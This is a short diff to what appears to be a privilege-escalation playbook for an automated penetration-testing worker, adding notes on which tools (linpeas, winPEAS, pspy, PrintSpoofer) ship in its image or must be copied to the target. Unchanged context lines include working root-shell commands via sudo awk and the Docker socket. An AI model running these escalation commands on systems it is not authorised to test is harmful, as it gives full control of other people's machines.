@@ -54,6 +54,7 @@ Order: misconfiguration → credential → sudo/capability → service → kerne
 sudo /usr/bin/awk 'BEGIN{system("/bin/sh")}'
 # docker group / socket
 docker -H unix:///var/run/docker.sock run -v /:/mnt --rm -it alpine chroot /mnt sh
+# no docker CLI in the worker image — run this on the target, or curl the socket API
 ```
 
 Windows: `PrintSpoofer`/`GodPotato` for SeImpersonate, `JuicyPotato` on older builds, always matching the OS build.
@@ -71,7 +72,7 @@ Windows: `PrintSpoofer`/`GodPotato` for SeImpersonate, `JuicyPotato` on older bu
 
 ## Tools
 
-`linpeas`, `winPEASx64.exe`, `pspy` (cron watching without root), `linux-exploit-suggester`, `GTFOBins` (reference), `PrintSpoofer`/`GodPotato` (Windows), `metasploit` `local_exploit_suggester`.
+`linpeas` and `winPEASx64.exe` (both in image — the `.exe` is Windows-side, copy it to the target), `pspy` (cron watching without root — **not in image**, drop it to the target or poll `/proc` by hand), `linux-exploit-suggester` (**not in image**; `searchsploit` on the kernel version is the in-image substitute), `GTFOBins` (reference), `PrintSpoofer`/`GodPotato` (Windows-side, not in image), `metasploit` `local_exploit_suggester`.
 
 ## Completion self-check
 
